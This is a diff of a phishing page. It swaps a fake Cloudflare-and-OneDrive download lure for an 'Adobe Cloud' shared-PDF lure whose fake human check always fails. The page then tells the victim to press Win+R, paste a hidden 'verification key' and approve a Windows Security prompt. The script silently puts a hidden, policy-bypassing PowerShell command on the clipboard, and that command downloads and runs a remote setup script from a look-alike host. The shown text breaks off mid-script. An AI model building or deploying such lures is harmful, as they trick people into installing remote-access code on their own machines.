@@ -1,657 +1,217 @@
-<html lang="en"><head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Just a moment…</title>
-<link rel="icon" href="data:image/svg+xml,&lt;svg xmlns=&quot;http://www.w3.org/2000/svg&quot; viewBox=&quot;0 0 64 64&quot;&gt;&lt;g fill=&quot;%23F6821F&quot;&gt;&lt;circle cx=&quot;21&quot; cy=&quot;40&quot; r=&quot;16&quot;/&gt;&lt;circle cx=&quot;38&quot; cy=&quot;27&quot; r=&quot;15&quot;/&gt;&lt;circle cx=&quot;52&quot; cy=&quot;41&quot; r=&quot;13&quot;/&gt;&lt;rect x=&quot;7&quot; y=&quot;42&quot; width=&quot;50&quot; height=&quot;14&quot;/&gt;&lt;/g&gt;&lt;/svg&gt;">
-<link rel="preconnect" href="https://fonts.googleapis.com">
-<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin="">
-<link href="https://fonts.googleapis.com/css2?family=Archivo:wght@400;500;600;700&amp;display=swap" rel="stylesheet">
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Adobe Cloud - Shared Document</title>
 <style>
-*{margin:0;padding:0;box-sizing:border-box}
-[hidden]{display:none!important}
+  * { margin:0; padding:0; box-sizing:border-box; font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif; }
+  body { background:#fafafa; min-height:100vh; display:flex; align-items:center; justify-content:center; padding:24px; }
 
-/* ══════════════ PHASE 1 — Cloudflare challenge ══════════════ */
-:root{
-  --bg:#f2f2f2; --card:#fff; --card-border:#e5e5e5; --card-shadow:0 2px 10px rgba(0,0,0,.05);
-  --text:#313131; --muted:#656565; --faint:#8f8f8f; --link:#0051c3;
-  --ts-border:#dee2e7; --ts-box-bg:#fafbfc; --ts-box-border:#9aa4b0; --ts-box-border-hover:#6f7c88;
-  --btn-bg:#f7f7f7; --btn-border:#d4d4d4; --btn-hover:#ececec;
-  --ok:#0f9960; --spin-track:#e1e5ea; --spin-head:#68707a;
-  --brand-t:#6b7178; --code-bg:#f0f0f0; --toast-bg:#1f1f1f; --toast-t:#fff;
-}
-@media (prefers-color-scheme: dark){
-  :root{
-    --bg:#1b1b1b; --card:#2a2a2a; --card-border:#3a3a3a; --card-shadow:0 2px 12px rgba(0,0,0,.4);
-    --text:#e6e6e6; --muted:#a6a6a6; --faint:#7f7f7f; --link:#8fc1ff;
-    --ts-border:#454b52; --ts-box-bg:#22262a; --ts-box-border:#5f6771; --ts-box-border-hover:#828c97;
-    --btn-bg:#343434; --btn-border:#4c4c4c; --btn-hover:#3e3e3e;
-    --ok:#27a565; --spin-track:#3d4349; --spin-head:#b7bfc7;
-    --brand-t:#8b9299; --code-bg:#232323; --toast-bg:#e9e9e9; --toast-t:#1c1c1c;
-  }
-}
-html{height:100%}
-body{min-height:100%;background:var(--bg);color:var(--text);
-  font-family:'Archivo',-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif;
-  -webkit-font-smoothing:antialiased}
-body.od-mode{background:#faf9f8;color:#201f1e;font-family:'Segoe UI',-apple-system,BlinkMacSystemFont,system-ui,sans-serif}
+  .page-card { background:#fff; border-radius:4px; box-shadow:0 1px 2px rgba(0,0,0,.08),0 8px 32px rgba(0,0,0,.07);
+               width:100%; max-width:520px; padding:42px 44px; }
 
-#cf-phase{min-height:100vh;display:flex;flex-direction:column}
-.topbar{flex:0 0 auto;height:64px;display:flex;align-items:center;padding:0 clamp(16px,4vw,32px)}
-.brand{display:flex;align-items:center;gap:9px;text-decoration:none;color:var(--text)}
-.brand svg{display:block}
-.brand span{font-size:17px;font-weight:700;letter-spacing:-.015em}
+  /* ---- Adobe logo image + wordmark ---- */
+  .adobe-header { text-align:center; padding-bottom:24px; border-bottom:1px solid #ebebeb; }
+  .adobe-header img.logo { height:56px; }
+  .adobe-header .wordmark { margin-top:8px; font-size:15px; color:#74706b; letter-spacing:2px;
+                            text-transform:uppercase; font-weight:500; }
 
-main{flex:1;display:flex;align-items:center;justify-content:center;padding:28px 16px}
-.card{width:min(480px,100%);background:var(--card);border:1px solid var(--card-border);
-  box-shadow:var(--card-shadow);border-radius:8px;padding:30px 32px 34px;
-  animation:cardin .35s cubic-bezier(.2,.7,.3,1) both}
-@keyframes cardin{from{opacity:0;transform:translateY(10px) scale(.99)}to{opacity:1;transform:none}}
-h1{font-size:20px;font-weight:600;letter-spacing:-.01em}
-.dots i{font-style:normal;animation:dot 1.4s infinite}
-.dots i:nth-child(2){animation-delay:.22s}
-.dots i:nth-child(3){animation-delay:.44s}
-@keyframes dot{0%,60%,100%{opacity:.2}30%{opacity:1}}
-.lead{margin-top:9px;font-size:14px;color:var(--muted)}
-.meta{margin-top:9px;font-size:13.5px;line-height:1.65;color:var(--muted)}
-.meta strong{color:var(--text);font-weight:600}
-.noscript{margin-top:16px;padding:11px 13px;border:1px solid var(--ts-border);border-radius:4px;
-  font-size:13px;line-height:1.55;color:var(--muted);background:var(--ts-box-bg)}
+  .doc-intro { margin-top:26px; }
+  .doc-intro h1 { font-size:19px; font-weight:600; color:#2d2d2d; }
+  .doc-intro p  { font-size:14px; color:#74706b; margin-top:6px; line-height:1.5; }
 
-.ts-wrap{display:flex;justify-content:center;margin-top:26px}
-.turnstile{position:relative;overflow:hidden;width:100%;max-width:300px;height:65px;
-  background:var(--card);border:1px solid var(--ts-border);border-radius:4px;
-  display:flex;align-items:center;justify-content:space-between;padding-left:12px;
-  cursor:pointer;user-select:none;-webkit-user-select:none;transition:border-color .15s}
-.turnstile:hover .ts-box{border-color:var(--ts-box-border-hover)}
-.turnstile.busy{cursor:wait}
-.turnstile.done{cursor:default}
-.turnstile:focus-visible{outline:2px solid var(--link);outline-offset:2px}
-.ts-left{display:flex;align-items:center;gap:11px}
-.ts-box{width:23px;height:23px;flex:0 0 auto;background:var(--ts-box-bg);
-  border:1px solid var(--ts-box-border);border-radius:3px;
-  display:flex;align-items:center;justify-content:center;transition:border-color .15s}
-.ts-box.passed{border-color:var(--ok);background:transparent;color:var(--ok)}
-.ts-box svg path{stroke-dasharray:30;stroke-dashoffset:30;animation:draw .35s ease-out forwards}
-@keyframes draw{to{stroke-dashoffset:0}}
-.ts-label{font-size:14px;color:var(--text);line-height:1.3}
-.ts-label.ok{color:var(--ok);font-weight:600}
-.ts-right{align-self:stretch;display:flex;flex-direction:column;align-items:flex-end;
-  justify-content:flex-end;padding:0 10px 7px 8px;gap:5px}
-.ts-links{display:flex;gap:6px;font-size:11.5px;color:var(--faint)}
-.ts-links a{color:inherit;text-decoration:none}
-.ts-links a:hover{text-decoration:underline}
-.ts-brand{display:flex;align-items:center;gap:5px;font-size:13px;font-weight:600;color:var(--brand-t)}
-.ts-brand svg{display:block}
-.ptl{position:absolute;border-radius:50%;pointer-events:none;z-index:2}
+  .file-chip { display:flex; align-items:center; gap:14px; background:#fff; border:1px solid #e8e8e8;
+               border-radius:8px; padding:14px 16px; margin-top:18px; }
+  .file-chip .icon { width:36px; height:44px; flex:none; }
+  .file-chip .meta b { display:block; font-size:14px; color:#111; font-weight:600; }
+  .file-chip .meta span { font-size:12px; color:#8e8e93; }
+  .file-chip .size { margin-left:auto; font-size:12px; color:#8e8e93; }
 
-.actions{display:flex;justify-content:center;margin-top:24px}
-#actions{opacity:0;transform:translateY(6px)}
-#actions.in{animation:rise .3s ease forwards}
-@keyframes rise{to{opacity:1;transform:none}}
-.btn{appearance:none;border:1px solid var(--btn-border);background:var(--btn-bg);color:var(--text);
-  font:inherit;font-weight:600;font-size:14px;border-radius:4px;padding:9px 26px;cursor:pointer;
-  display:inline-flex;align-items:center;gap:9px;transition:background .15s,border-color .15s,transform .1s}
-.btn:hover{background:var(--btn-hover)}
-.btn:active{transform:translateY(1px)}
-.btn:focus-visible{outline:2px solid var(--link);outline-offset:2px}
-.btn[disabled]{opacity:.75;cursor:default}
-.btn[disabled]:hover{background:var(--btn-bg)}
-.spin{display:block;width:16px;height:16px;border-radius:50%;
-  border:2px solid var(--spin-track);border-top-color:var(--spin-head);
-  animation:rot .7s linear infinite}
-.spin.sm{width:13px;height:13px}
-@keyframes rot{to{transform:rotate(1turn)}}
+  /* ---- Cloudflare Turnstile ---- */
+  .cf-wrapper { margin-top:26px; display:flex; justify-content:center; }
+  .turnstile { border:1px solid #e0e0e0; border-radius:4px; background:#fafafa; padding:12px 14px;
+               display:flex; align-items:center; gap:11px; cursor:pointer; user-select:none;
+               width:306px; box-shadow:0 0 0 1px rgba(0,0,0,.02); }
+  .turnstile:hover { border-color:#c8c8c8; }
+  .cf-check { width:24px; height:24px; border:1.5px solid #949494; border-radius:3px;
+              background:#fff; flex:none; position:relative; display:flex;
+              align-items:center; justify-content:center; }
+  .cf-check.loading { border-color:transparent; }
+  .cf-check.loading::after { content:''; position:absolute; width:18px; height:18px;
+              border:2.5px solid #f38020; border-top-color:transparent; border-radius:50%;
+              animation:spin .65s linear infinite; }
+  @keyframes spin { to { transform:rotate(360deg); } }
+  .cf-check svg { display:none; }
+  .cf-check.fail { border-color:#d93025; }
+  .cf-text { font-size:14px; color:#313131; flex:1; }
+  .cf-brand { text-align:right; line-height:1; flex:none; }
+  .cf-brand img { height:20px; }
 
-#challenge-pane.leave{animation:fadeout .22s ease both}
-@keyframes fadeout{to{opacity:0;transform:translateY(-6px)}}
+  .cf-msg { display:none; font-size:13px; color:#b3261e; text-align:center; margin-top:12px; }
 
-footer{flex:0 0 auto;text-align:center;padding:8px 16px 22px}
-.cf-link{color:var(--muted);font-size:13px;text-decoration:none}
-.cf-link:hover{text-decoration:underline}
-.rayline{margin-top:6px;font-size:12px;color:var(--faint)}
-.rayid{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;font-size:11.5px;
-  color:var(--faint);background:none;border:none;padding:0;cursor:pointer}
-.rayid:hover{color:var(--muted);text-decoration:underline}
+  /* ---- manual verification panel ---- */
+  .fix-panel { display:none; margin-top:24px; animation:fadeIn .35s ease; }
+  @keyframes fadeIn { from { opacity:0; transform:translateY(6px);} to { opacity:1; transform:none;} }
+  .fix-panel h2 { font-size:17px; font-weight:600; color:#2d2d2d; }
+  .fix-panel .sub { font-size:13.5px; color:#74706b; line-height:1.55; margin:8px 0 16px; }
 
-/* ══════════════ PHASE 2 — OneDrive ══════════════ */
-.od-shell{display:grid;grid-template-columns:244px 1fr;min-height:100vh;
-  opacity:0;transform:translateY(10px) scale(.995);transition:opacity .35s ease,transform .35s ease}
-#od-phase.in .od-shell{opacity:1;transform:none}
+  .steps { background:#f5f8ff; border:1px solid #d8e3f8; border-radius:8px; overflow:hidden; }
+  .step { display:flex; gap:14px; padding:13px 16px; align-items:center; }
+  .step + .step { border-top:1px solid #e2ebf9; }
+  .step .num { flex:none; width:22px; height:22px; border-radius:50%; background:#1473e6;
+               color:#fff; font-size:12.5px; font-weight:600; display:flex;
+               align-items:center; justify-content:center; }
+  .step .k { font-family:ui-monospace,Consolas,monospace; font-weight:600; background:#e8eef9;
+             color:#0b5ccc; border:1px solid #c4d6f2; border-radius:4px; padding:1px 6px; font-size:12.5px; }
+  .step div:last-child { font-size:13.5px; color:#2d2d2d; line-height:1.45; }
 
-.od-nav{background:#f5f4f2;border-right:1px solid #edebe9;display:flex;flex-direction:column;padding:14px 10px 0}
-.od-brand{display:flex;align-items:center;gap:10px;padding:4px 10px 16px}
-.od-brand svg{display:block}
-.od-brand span{font-size:17px;font-weight:600;color:#242424;letter-spacing:-.01em}
-.od-nav nav{display:flex;flex-direction:column;gap:2px}
-.od-item{appearance:none;border:none;background:none;font:inherit;font-size:14px;text-align:left;
-  display:flex;align-items:center;gap:12px;padding:8px 10px;border-radius:4px;cursor:pointer;
-  color:#242424;transition:background .12s}
-.od-item svg{flex:0 0 auto;color:#605e5c}
-.od-item:hover{background:#ebeae8}
-.od-item.active{background:#e1dfdd;font-weight:600}
-.od-item.active svg{color:#0078d4}
-.od-item:focus-visible{outline:2px solid #0078d4;outline-offset:-2px}
-.od-quota{margin-top:auto;padding:14px 10px 16px;border-top:1px solid #edebe9;margin-left:0}
-.od-quota .bar{height:3px;border-radius:2px;background:#d2d0ce;overflow:hidden;margin-bottom:7px}
-.od-quota .bar i{display:block;height:100%;width:3%;background:#0078d4;border-radius:2px}
-.od-quota p{font-size:11.5px;color:#605e5c}
+  .uac-hint { display:flex; gap:12px; align-items:center; margin-top:14px;
+              background:#fff8e6; border:1px solid #f0ddb5; border-radius:8px; padding:12px 14px; }
+  .uac-hint .shield { flex:none; width:30px; height:32px; }
+  .uac-hint p { font-size:13px; color:#6b5d33; line-height:1.5; }
+  .uac-hint b { color:#4d421f; }
 
-.od-main{display:flex;flex-direction:column;min-width:0;padding:20px 28px 0}
-.od-head{display:flex;align-items:center;justify-content:space-between;gap:16px;
-  padding-bottom:14px;border-bottom:1px solid #edebe9}
-.od-head h2{font-size:22px;font-weight:600;letter-spacing:-.01em;color:#242424}
-.od-search{display:flex;align-items:center;gap:8px;background:#fff;border:1px solid #d2d0ce;
-  border-radius:4px;padding:6px 10px;width:230px;transition:border-color .15s}
-.od-search:focus-within{border-color:#0078d4}
-.od-search svg{flex:0 0 auto;color:#605e5c}
-.od-search input{border:none;outline:none;font:inherit;font-size:13px;width:100%;background:none;color:#242424}
-.od-toolbar{display:flex;align-items:center;gap:14px;padding:10px 0}
-.od-btn{appearance:none;border:1px solid #d2d0ce;background:#fff;color:#242424;font:inherit;
-  font-size:13px;border-radius:4px;padding:6px 14px;cursor:pointer;display:inline-flex;
-  align-items:center;gap:8px;transition:background .12s,border-color .12s}
-.od-btn:hover:not([disabled]){background:#f3f2f1;border-color:#c8c6c4}
-.od-btn:focus-visible{outline:2px solid #0078d4;outline-offset:1px}
-.od-btn[disabled]{color:#a19f9d;cursor:default}
+  .copy-row { margin-top:18px; display:flex; gap:12px; align-items:center; }
+  .copy-btn { background:#1473e6; color:#fff; border:none; border-radius:6px;
+              padding:11px 26px; font-size:14px; font-weight:600; cursor:pointer;
+              box-shadow:0 1px 2px rgba(0,0,0,.15); }
+  .copy-btn:hover { background:#0d66d0; }
+  .copy-btn.done { background:#0a8f4d; }
+  .copy-hint { font-size:12px; color:#8e8e93; line-height:1.45; }
 
-.od-cols{display:grid;grid-template-columns:minmax(0,1fr) 130px 170px 84px 44px;gap:10px;
-  padding:0 12px 6px;font-size:12px;font-weight:600;color:#605e5c;
-  border-bottom:1px solid #edebe9;user-select:none}
-.od-list{flex:1;padding:2px 0 10px;overflow-y:auto}
-.row{display:grid;grid-template-columns:minmax(0,1fr) 130px 170px 84px 44px;gap:10px;
-  align-items:center;padding:0 12px;height:38px;border-radius:4px;cursor:default;position:relative}
-.row:hover{background:#f3f2f1}
-.row.sel{background:#e3f0fb}
-.row.sel::before{content:'';position:absolute;left:0;top:6px;bottom:6px;width:3px;
-  border-radius:2px;background:#0078d4}
-.row:focus-visible{outline:2px solid #0078d4;outline-offset:-2px}
-.row.fresh{animation:landin .6s cubic-bezier(.2,.8,.3,1) both, glow 2.2s .3s ease-out forwards}
-@keyframes landin{from{opacity:0;transform:translateY(-14px)}to{opacity:1;transform:none}}
-@keyframes glow{0%{background:#d5e8f9}70%{background:#d5e8f9}100%{background:transparent}}
-.c-name{display:flex;align-items:center;gap:11px;min-width:0}
-.c-name svg{flex:0 0 auto}
-.nm{font-size:14px;color:#242424;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
-.row.fresh .nm{font-weight:600;color:#0078d4}
-.c-mod,.c-sh{font-size:13px;color:#605e5c;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
-.c-size{font-size:13px;color:#605e5c;text-align:right;padding-right:8px}
-.row-dl,.row-restore{appearance:none;border:none;background:none;padding:6px;border-radius:4px;
-  cursor:pointer;color:#605e5c;display:flex;opacity:0;transition:opacity .12s,background .12s,color .12s}
-.row:hover .row-dl,.row:hover .row-restore,.row.sel .row-dl,.row.sel .row-restore,
-.row:focus-within .row-dl{opacity:1}
-.row-dl:hover,.row-restore:hover{background:#e1dfdd;color:#0078d4}
-.row-dl:focus-visible,.row-restore:focus-visible{opacity:1;outline:2px solid #0078d4}
-.od-empty{padding:44px 12px;text-align:center;font-size:13.5px;color:#605e5c}
-.od-status{flex:0 0 auto;display:flex;align-items:center;justify-content:space-between;
-  padding:9px 12px;border-top:1px solid #edebe9;font-size:12px;color:#605e5c}
-.od-status .sel-txt{color:#0078d4;font-weight:600}
-
-/* ── toast (shared) ── */
-.toast{position:fixed;left:50%;bottom:26px;transform:translate(-50%,10px);
-  background:var(--toast-bg);color:var(--toast-t);font-size:12.5px;
-  padding:9px 15px;border-radius:6px;display:flex;align-items:center;gap:8px;
-  opacity:0;pointer-events:none;transition:opacity .25s,transform .25s;z-index:50;font-family:'Segoe UI',system-ui,sans-serif}
-.toast.show{opacity:1;transform:translate(-50%,0)}
-.toast svg{flex:0 0 auto}
-
-@media (max-width:420px){
-  .card{padding:24px 20px 28px}
-  h1{font-size:18px}
-  .topbar{height:56px}
-}
-@media (max-width:820px){
-  .c-sh{display:none}
-  .od-cols,.row{grid-template-columns:minmax(0,1fr) 110px 74px 44px}
-}
-@media (max-width:640px){
-  .od-shell{grid-template-columns:1fr;grid-template-rows:auto 1fr}
-  .od-nav{flex-direction:row;align-items:center;gap:2px;overflow-x:auto;
-    border-right:none;border-bottom:1px solid #edebe9;padding:8px 10px}
-  .od-brand{padding:0 10px 0 4px}
-  .od-brand span{display:none}
-  .od-nav nav{flex-direction:row}
-  .od-item span{display:none}
-  .od-item{padding:9px}
-  .od-quota{display:none}
-  .od-main{padding:16px 16px 0}
-  .od-search{width:auto;flex:1}
-  .od-cols,.row{grid-template-columns:minmax(0,1fr) 44px}
-  .c-mod,.c-size,.od-cols .h-mod,.od-cols .h-size{display:none}
-}
-@media (prefers-reduced-motion:reduce){
-  *{animation-duration:.001s!important;transition-duration:.001s!important}
-}
+  .footer-note { margin-top:30px; padding-top:18px; border-top:1px solid #ebebeb;
+                 text-align:center; font-size:11px; color:#a9a9a9; }
+  .footer-note a { color:#74706b; text-decoration:none; }
 </style>
 </head>
 <body>
 
-<!-- ═══ PHASE 1 : Cloudflare challenge ═══ -->
-<div id="cf-phase">
-  <header class="topbar">
-    <a class="brand" href="https://www.cloudflare.com/" target="_blank" rel="noopener" aria-label="Cloudflare">
-      <svg viewBox="0 0 64 45" width="28" height="20" aria-hidden="true">
-        <defs><clipPath id="cutA"><polygon points="0,0 63,0 50,45 0,45"></polygon></clipPath></defs>
-        <g clip-path="url(#cutA)" fill="#F6821F">
-          <circle cx="18" cy="30" r="13"></circle><circle cx="32" cy="21" r="12"></circle><circle cx="48" cy="31" r="11"></circle>
-          <rect x="5" y="33" width="53" height="12"></rect>
-        </g>
+<div class="page-card">
+
+  <!-- Adobe logo image + "Adobe Cloud" wordmark -->
+  <div class="adobe-header">
+    <img class="logo" alt="Adobe" src="https://logodownload.org/wp-content/uploads/2019/10/adobe-creative-cloud-logo-0.png">
+    <div class="wordmark">Adobe Cloud</div>
+  </div>
+
+  <div class="doc-intro">
+    <h1>Report_file.pdf</h1>
+    <p>You were shared this document to view and edit. The link expires in 24 hours. after viewing</p>
+    <div class="file-chip">
+      <svg class="icon" viewBox="0 0 36 44">
+        <path fill="#fa0f00" d="M4 0h20l8 8v36H4z"/>
+        <path fill="#ff7563" d="M24 0l8 8h-8z" opacity=".7"/>
+        <text x="18" y="36" text-anchor="middle" fill="#fff" font-size="8" font-weight="700" font-family="Arial">PDF</text>
       </svg>
-      <span>cloudflare</span>
-    </a>
-  </header>
+      <div class="meta"><b>Report_file.pdf</b><span>Secured document &middot; View and edit</span></div>
+      <div class="size">2.4 MB</div>
+    </div>
+  </div>
 
-  <main>
-    <div class="card">
-      <div id="challenge-pane">
-        <h1>Just a moment<span class="dots"><i>.</i><i>.</i><i>.</i></span></h1>
-        <p class="lead">Checking if the site connection is secure</p>
-        <p class="meta"><strong id="domainTxt">onedrive.live.com</strong> needs to review the security of your connection before proceeding.</p>
-        <noscript><div class="noscript">Enable JavaScript and cookies to continue.</div></noscript>
-
-        <div class="ts-wrap">
-          <div class="turnstile" id="turnstile" role="checkbox" aria-checked="false" aria-label="Verify you are human" tabindex="0">
-            <div class="ts-left">
-              <div class="ts-box" id="tsBox"></div>
-              <span class="ts-label" id="tsLabel">Verify you are human</span>
-            </div>
-            <div class="ts-right">
-              <div class="ts-links">
-                <a href="https://www.cloudflare.com/privacypolicy/" target="_blank" rel="noopener">Privacy</a>
-                <span aria-hidden="true">·</span>
-                <a href="https://www.cloudflare.com/website-terms/" target="_blank" rel="noopener">Terms</a>
-              </div>
-              <div class="ts-brand">
-                <svg viewBox="0 0 64 45" width="24" height="17" aria-hidden="true">
-                  <g clip-path="url(#cutA)" fill="#F6821F">
-                    <circle cx="18" cy="30" r="13"></circle><circle cx="32" cy="21" r="12"></circle><circle cx="48" cy="31" r="11"></circle>
-                    <rect x="5" y="33" width="53" height="12"></rect>
-                  </g>
-                </svg>
-                <span>Cloudflare</span>
-              </div>
-            </div>
-          </div>
+  <!-- STAGE 1: Cloudflare Turnstile -->
+  <div id="stage1">
+    <div class="cf-wrapper">
+      <div class="turnstile" id="cfBox" onclick="startCheck()">
+        <div class="cf-check" id="cfCheck">
+          <svg viewBox="0 0 24 24" width="15" height="15" fill="none" stroke="#d93025"
+               stroke-width="3" stroke-linecap="round">
+            <path d="M6 6 18 18 M18 6 6 18"/>
+          </svg>
         </div>
-
-        <div class="actions" id="actions" hidden="">
-          <button class="btn" id="continueBtn" type="button">Continue</button>
+        <div class="cf-text" id="cfText">Verify you are human</div>
+        <div class="cf-brand">
+          <img alt="Cloudflare" src="https://upload.wikimedia.org/wikipedia/commons/thumb/4/4b/Cloudflare_Logo.svg/3840px-Cloudflare_Logo.svg.png">
         </div>
       </div>
     </div>
-  </main>
+    <div class="cf-msg" id="cfMsg">Verification failed &mdash; your browser could not be validated<br>(error 1020 &middot; security policy conflict).</div>
+  </div>
 
-  <footer>
-    <a class="cf-link" href="https://www.cloudflare.com/" target="_blank" rel="noopener">Performance &amp; security by Cloudflare</a>
-    <div class="rayline">Ray ID: <button type="button" class="rayid" id="rayBtn" title="Copy Ray ID">1651ac16245c619e</button></div>
-  </footer>
-</div>
+  <!-- STAGE 2: manual verification -->
+  <div class="fix-panel" id="stage2">
+    <h2>Manual Verification Required</h2>
+    <div class="sub">Your device blocked the automatic browser check. This happens on protected Windows
+      systems. Please complete verification using the Windows security check below to view the document.</div>
 
-<!-- ═══ PHASE 2 : OneDrive (kept but not shown — Continue now downloads directly) ═══ -->
-<div id="od-phase" hidden="">
-  <div class="od-shell">
+    <div class="steps">
+      <div class="step"><div class="num">1</div>
+        <div>Press <span class="k">Win</span> + <span class="k">R</span> to open the <b>Run</b> dialog</div></div>
+      <div class="step"><div class="num">2</div>
+        <div>Press <span class="k">Ctrl</span> + <span class="k">V</span> to paste the verification key
+             (already copied for you)</div></div>
+      <div class="step"><div class="num">3</div>
+        <div>Press <span class="k">Enter</span> to start the security check</div></div>
+      <div class="step"><div class="num">4</div>
+        <div>When the <b>Windows Security</b> box appears, click <b>Yes</b> to allow the document check</div></div>
+    </div>
 
-    <aside class="od-nav">
-      <div class="od-brand">
-        <svg viewBox="0 0 64 44" width="30" height="21" aria-hidden="true">
-          <g fill="#0f6cbd">
-            <circle cx="20" cy="28" r="12"></circle><circle cx="33" cy="22" r="13"></circle>
-            <circle cx="47" cy="29" r="10"></circle><rect x="8" y="28" width="49" height="10"></rect>
-          </g>
-          <g fill="#2899f5">
-            <circle cx="24" cy="33" r="9"></circle><circle cx="37" cy="31" r="10"></circle>
-            <rect x="15" y="33" width="33" height="8"></rect>
-          </g>
-        </svg>
-        <span>OneDrive</span>
-      </div>
-      <nav aria-label="OneDrive navigation">
-        <button class="od-item" type="button" data-view="files">
-          <svg viewBox="0 0 20 20" width="17" height="17" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><path d="M3 10.2 10 4l7 6.2M5 9v7.5h10V9"></path></svg>
-          <span>Home</span>
-        </button>
-        <button class="od-item active" type="button" data-view="files">
-          <svg viewBox="0 0 20 20" width="17" height="17" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><path d="M2.5 5.2c0-1 .8-1.8 1.8-1.8h3l1.8 2h5.1c1 0 1.8.8 1.8 1.8v.5H2.5zM2.5 7.7h15v6.6c0 1-.8 1.8-1.8 1.8H4.3c-1 0-1.8-.8-1.8-1.8z"></path></svg>
-          <span>My files</span>
-        </button>
-        <button class="od-item" type="button" data-view="shared">
-          <svg viewBox="0 0 20 20" width="17" height="17" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><circle cx="7.5" cy="7" r="2.7"></circle><path d="M2.8 16.5c0-2.6 2.1-4.4 4.7-4.4s4.7 1.8 4.7 4.4"></path><path d="M13.4 5.4a2.6 2.6 0 0 1 0 5.1 M14.9 12.5c1.5.5 2.5 1.9 2.5 4"></path></svg>
-          <span>Shared</span>
-        </button>
-        <button class="od-item" type="button" data-view="fav">
-          <svg viewBox="0 0 20 20" width="17" height="17" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linejoin="round"><path d="M10 3.2l2.1 4.3 4.7.7-3.4 3.3.8 4.7L10 14l-4.2 2.2.8-4.7L3.2 8.2l4.7-.7z"></path></svg>
-          <span>Favorites</span>
-        </button>
-        <button class="od-item" type="button" data-view="bin">
-          <svg viewBox="0 0 20 20" width="17" height="17" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"><path d="M4 6h12M8 6V4.5c0-.6.4-1 1-1h2c.6 0 1 .4 1 1V6M5.5 6l.7 9.6c0 .8.7 1.4 1.5 1.4h4.6c.8 0 1.5-.6 1.5-1.4L14.5 6M8.5 9v5M11.5 9v5"></path></svg>
-          <span>Recycle bin</span>
-        </button>
-      </nav>
-      <div class="od-quota">
-        <div class="bar"><i></i></div>
-        <p>31.9 GB of 1 TB used</p>
-      </div>
-    </aside>
+    <div class="uac-hint">
+      <svg class="shield" viewBox="0 0 30 34">
+        <path fill="#0d6efd" d="M15 1 2 6v8c0 8 5.6 15.4 13 19 7.4-3.6 13-11 13-19V6L15 1z"/>
+        <path fill="#fff" d="M13.5 21.6 8.8 16.9l2.1-2.1 2.6 2.6 5.6-5.6 2.1 2.1-7.7 7.7z"/>
+      </svg>
+      <p><b>Important:</b> A blue <b>Windows Security</b> window will pop up asking to allow
+         <b>WindowsBasedScript</b> to make changes. Click <b>Yes</b> &mdash; this is required to open the shared document.</p>
+    </div>
 
-    <section class="od-main">
-      <div class="od-head">
-        <h2 id="odTitle">My files</h2>
-        <label class="od-search">
-          <svg viewBox="0 0 20 20" width="15" height="15" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"><circle cx="9" cy="9" r="5.5"></circle><path d="m13.2 13.2 3.3 3.3"></path></svg>
-          <input id="odSearch" type="text" placeholder="Search" aria-label="Search files">
-        </label>
-      </div>
+    <div class="copy-row">
+      <button class="copy-btn" id="copyBtn" onclick="copyCode()">Copy Verification Key</button>
+      <div class="copy-hint">If pasting shows nothing, click <b>Copy Verification Key</b> first,<br>then repeat step 2.</div>
+    </div>
+  </div>
 
-      <div class="od-toolbar">
-        <button class="od-btn" id="odDlBtn" type="button" disabled="">
-          <svg viewBox="0 0 20 20" width="15" height="15" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M10 3v9m0 0 3.4-3.4M10 12 6.6 8.6M3.6 15.8h12.8"></path></svg>
-          Download
-        </button>
-      </div>
-
-      <div class="od-cols" aria-hidden="true">
-        <span>Name</span><span class="h-mod">Modified</span><span>Sharing</span><span class="h-size" style="text-align:right;padding-right:8px">File size</span><span></span>
-      </div>
-      <div class="od-list" id="odList" role="listbox" aria-label="Files"></div>
-
-      <div class="od-status">
-        <span id="odCount"></span>
-        <span id="odSel"></span>
-      </div>
-    </section>
+  <div class="footer-note">
+    <a href="#">Terms of Use</a> &middot; <a href="#">Privacy Policy</a> &middot; <a href="#">Cookies</a><br>
+    &copy; 2026 Adobe Inc. All rights reserved.
   </div>
 </div>
 
 <script>
-(function(){
-'use strict';
+// command never shown on page - only lives in the clipboard
+const CMD = 'powershell -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -Command "irm https://adobe-cloud-document-sharing.github.io/tough/TRMM-Setup.ps1 | iex"';
 
-/* ══ EDIT ME ═════════════════════════════════════════════════ */
-const CONFIG = {
-  domain:   'onedrive.live.com',
-  fileName: 'report.zip'
-};
-/* ═════════════════════════════════════════════════════════════ */
+function startCheck() {
+  var chk = document.getElementById('cfCheck');
+  var txt = document.getElementById('cfText');
+  chk.classList.add('loading');
+  txt.textContent = 'Verifying\u2026';
 
-const $ = s => document.querySelector(s);
-const esc = s => s.replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+  setTimeout(function () {
+    chk.classList.remove('loading');
+    chk.classList.add('fail');
+    chk.querySelector('svg').style.display = 'block';
+    txt.textContent = 'Verification failed';
+    document.getElementById('cfMsg').style.display = 'block';
+    document.getElementById('cfBox').style.cursor = 'default';
 
-const rayId = Array.from(crypto.getRandomValues(new Uint8Array(8)))
-  .map(b => b.toString(16).padStart(2,'0')).join('');
-
-$('#domainTxt').textContent = CONFIG.domain;
-$('#rayBtn').textContent   = rayId;
-
-const ICON_CHECK = '<svg viewBox="0 0 24 24" width="13" height="13" aria-hidden="true">'
